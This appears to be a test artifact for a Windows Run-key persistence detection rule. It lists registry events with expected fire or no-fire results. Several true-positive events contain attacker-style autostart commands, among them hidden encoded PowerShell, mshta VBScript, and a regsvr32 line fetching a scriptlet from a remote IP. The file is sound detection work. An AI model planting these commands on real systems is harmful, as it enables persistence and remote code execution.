@@ -1,0 +1,365 @@
+{
+ "automaton": {
+  "atoms": 7,
+  "classes": 42,
+  "fields": 2,
+  "states": 447,
+  "tests": 18
+ },
+ "automaton_sha256": "4f860cbbe2a2df52b0bf5b3ea1820ff14d9f8ba086bf63dbc29b01c7b48cb9cb",
+ "digest": "4bf721a56d773c8ef0dcc483c2fc013a74201ec8e228910b78d232ffc6c495d6",
+ "format": 1,
+ "kind": "rule",
+ "rule": "T1547.001_registry_run_key_persistence",
+ "rule_file": "detect/detections/T1547.001_registry_run_key_persistence/rule.yml",
+ "rule_sha256": "58e0af67fa834a568f6ae172ec9caf505ae38cce0912430de767a2236c38ebdf",
+ "unicode": "15.1.0",
+ "witnesses": [
+  {
+   "event": {
+    "Details": "pwsh",
+    "TargetObject": "\\software\\microsoft\\windows\\currentversion\\run\\"
+   },
+   "fires": true,
+   "name": "shortest event that fires"
+  },
+  {
+   "event": {
+    "Details": "pwsh",
+    "TargetObject": "\\software\\microsoft\\windows\\currentversion\\ru\\"
+   },
+   "fires": false,
+   "name": "nearest event that stays quiet"
+  },
+  {
+   "event": {
+    "Details": "powershell -nop -w hidden -enc ZQBjAGgAbwA=",
+    "TargetObject": "HKU\\S-1-5-21-1\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater"
+   },
+   "fires": true,
+   "name": "behaviour A Run key launching a script interpreter #1"
+  },
+  {
+   "event": {
+    "Details": "C:\\Users\\alice\\updater.exe",
+    "TargetObject": "HKU\\S-1-5-21-1\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Sync"
+   },
+   "fires": true,
+   "name": "behaviour A binary dropped straight into a user profile #1"
+  },
+  {
+   "event": {
+    "Details": "C:\\Users\\bob\\AppData\\Roaming\\winupd.exe",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Users\\bob\\Downloads\\invoice.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\WinUpdate",
+    "_case": "HKCU Run -> Roaming exe"
+   },
+   "fires": true,
+   "name": "true_positive #1"
+  },
+  {
+   "event": {
+    "Details": "powershell.exe -w hidden -nop -c \"iex(gc C:\\ProgramData\\a.txt)\"",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Sec",
+    "_case": "HKLM Run -> powershell"
+   },
+   "fires": true,
+   "name": "true_positive #2"
+  },
+  {
+   "event": {
+    "Details": "mshta.exe vbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"calc\"\"\")",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\x",
+    "_case": "RunOnce -> mshta"
+   },
+   "fires": true,
+   "name": "true_positive #3"
+  },
+  {
+   "event": {
+    "Details": "C:\\Users\\bob\\AppData\\Local\\x7f2k\\helper.exe",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Users\\bob\\Downloads\\setup.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Helper",
+    "_case": "HKCU Run -> random folder under AppData\\Local"
+   },
+   "fires": true,
+   "name": "true_positive #4"
+  },
+  {
+   "event": {
+    "Details": "powershell.exe -w hidden -nop -File C:\\PerfLogs\\m.ps1",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Maint",
+    "_case": "Run -> powershell script outside the usual folders"
+   },
+   "fires": true,
+   "name": "true_positive #5"
+  },
+  {
+   "event": {
+    "Details": "mshta.exe \\\\fs01\\pub\\login.hta",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\Upd",
+    "_case": "RunOnce -> mshta remote HTA"
+   },
+   "fires": true,
+   "name": "true_positive #6"
+  },
+  {
+   "event": {
+    "Details": "wscript.exe //B //E:vbscript C:\\PerfLogs\\upd.log",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Logon",
+    "_case": "Run -> wscript"
+   },
+   "fires": true,
+   "name": "true_positive #7"
+  },
+  {
+   "event": {
+    "Details": "cscript.exe //nologo C:\\PerfLogs\\m.js",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Inv",
+    "_case": "Run -> cscript"
+   },
+   "fires": true,
+   "name": "true_positive #8"
+  },
+  {
+   "event": {
+    "Details": "rundll32.exe C:\\PerfLogs\\shellx.dll,Control_RunDLL",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Shell",
+    "_case": "Run -> rundll32 DLL export"
+   },
+   "fires": true,
+   "name": "true_positive #9"
+  },
+  {
+   "event": {
+    "Details": "regsvr32.exe /s /n /u /i:http://203.0.113.9/r.sct scrobj.dll",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Reg",
+    "_case": "Run -> regsvr32 squiblydoo"
+   },
+   "fires": true,
+   "name": "true_positive #10"
+  },
+  {
+   "event": {
+    "Details": "cmd /c start /min C:\\PerfLogs\\run.cmd",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKLM\\Software\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\Run\\Start",
+    "_case": "Run -> cmd /c"
+   },
+   "fires": true,
+   "name": "true_positive #11"
+  },
+  {
+   "event": {
+    "Details": "C:\\Windows\\system32\\cmd.exe /c C:\\PerfLogs\\a.bat",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Svc",
+    "_case": "Run -> cmd.exe /c"
+   },
+   "fires": true,
+   "name": "true_positive #12"
+  },
+  {
+   "event": {
+    "Computer": "LAB-WS01.lab.local",
+    "Details": "C:\\Users\\labuser\\AppData\\Local\\Temp\\rasd_1a2b3c4d.exe",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1104\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\rasd_1a2b3c4d",
+    "User": "LAB\\labuser",
+    "_case": "red: run_key_persistence emulation"
+   },
+   "fires": true,
+   "name": "true_positive #13"
+  },
+  {
+   "event": {
+    "Details": "\"C:\\Windows\\Tasks\\updater.exe\" /background",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Users\\Public\\Downloads\\setup.exe",
+    "TargetObject": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\",
+    "_case": "hidden Run value (empty name) starting a binary from Windows\\Tasks, a folder standard users can write (a shape public data showed)"
+   },
+   "fires": true,
+   "name": "true_positive #14"
+  },
+  {
+   "event": {
+    "Details": "C:\\Users\\bob\\AppData\\Local\\Microsoft\\Teams\\evil.exe",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Users\\bob\\Downloads\\setup.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\TeamsHelper",
+    "_case": "binary dropped under the Teams folder is not Teams (filter must not hide it)"
+   },
+   "fires": true,
+   "name": "true_positive #15"
+  },
+  {
+   "event": {
+    "Details": "\"C:\\Users\\bob\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\" /background & C:\\Users\\bob\\AppData\\Roaming\\s.exe",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDrive",
+    "_case": "OneDrive path with a command appended after it"
+   },
+   "fires": true,
+   "name": "true_positive #16"
+  },
+  {
+   "event": {
+    "Details": "C:\\ProgramData\\upd\\u.exe",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\SysWOW64\\reg.exe",
+    "TargetObject": "HKLM\\Software\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\Upd",
+    "_case": "WOW6432Node RunOnce -> AppData"
+   },
+   "fires": true,
+   "name": "true_positive #17"
+  },
+  {
+   "event": {
+    "Details": "pwsh.exe -nop -w hidden -File C:\\PerfLogs\\c.ps1",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Core",
+    "_case": "Run -> PowerShell 7 (pwsh)"
+   },
+   "fires": true,
+   "name": "true_positive #18"
+  },
+  {
+   "event": {
+    "Details": "%TEMP%\\svc.exe",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\reg.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Tmp",
+    "_case": "REG_EXPAND_SZ data keeps %TEMP% unexpanded"
+   },
+   "fires": true,
+   "name": "true_positive #19"
+  },
+  {
+   "event": {
+    "Details": "C:\\Users\\bob\\sync.exe",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Users\\bob\\Downloads\\setup.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Sync",
+    "_case": "binary straight in the user profile root"
+   },
+   "fires": true,
+   "name": "true_positive #20"
+  },
+  {
+   "event": {
+    "Details": "\"C:\\Users\\bob\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\" /background",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Users\\bob\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDrive",
+    "_case": "OneDrive"
+   },
+   "fires": false,
+   "name": "true_negative #1"
+  },
+  {
+   "event": {
+    "Details": "\"C:\\Program Files\\Realtek\\Audio\\RtkAudUService64.exe\" -background",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Program Files\\Realtek\\Audio\\setup.exe",
+    "TargetObject": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\RtkAudUService",
+    "_case": "Program Files app"
+   },
+   "fires": false,
+   "name": "true_negative #2"
+  },
+  {
+   "event": {
+    "Details": "C:\\Users\\bob\\AppData\\Roaming\\notes.txt",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\explorer.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RecentDocs\\x",
+    "_case": "suspicious data but non-Run key"
+   },
+   "fires": false,
+   "name": "true_negative #3"
+  },
+  {
+   "event": {
+    "Details": "C:\\Users\\bob\\AppData\\Local\\Microsoft\\Teams\\Update.exe --processStart \"Teams.exe\" --process-start-args \"--system-initiated\"",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Users\\bob\\AppData\\Local\\Microsoft\\Teams\\Update.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\com.squirrel.Teams.Teams",
+    "_case": "classic Teams per-user autostart"
+   },
+   "fires": false,
+   "name": "true_negative #4"
+  },
+  {
+   "event": {
+    "Details": "\"C:\\Program Files\\WindowsApps\\MSTeams_24000.0.0.0_x64__8wekyb3d8bbwe\\ms-teams.exe\" msteams:system-initiated",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\explorer.exe",
+    "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\MSTeams",
+    "_case": "new Teams (MSIX) autostart from Program Files WindowsApps"
+   },
+   "fires": false,
+   "name": "true_negative #5"
+  },
+  {
+   "event": {
+    "Details": "%ProgramFiles%\\Vendor\\agent.exe -tray",
+    "EventID": 13,
+    "EventType": "SetValue",
+    "Image": "C:\\Windows\\System32\\msiexec.exe",
+    "TargetObject": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Vendor",
+    "_case": "unexpanded variable that is not a user-writable folder"
+   },
+   "fires": false,
+   "name": "true_negative #6"
+  }
+ ]
+}
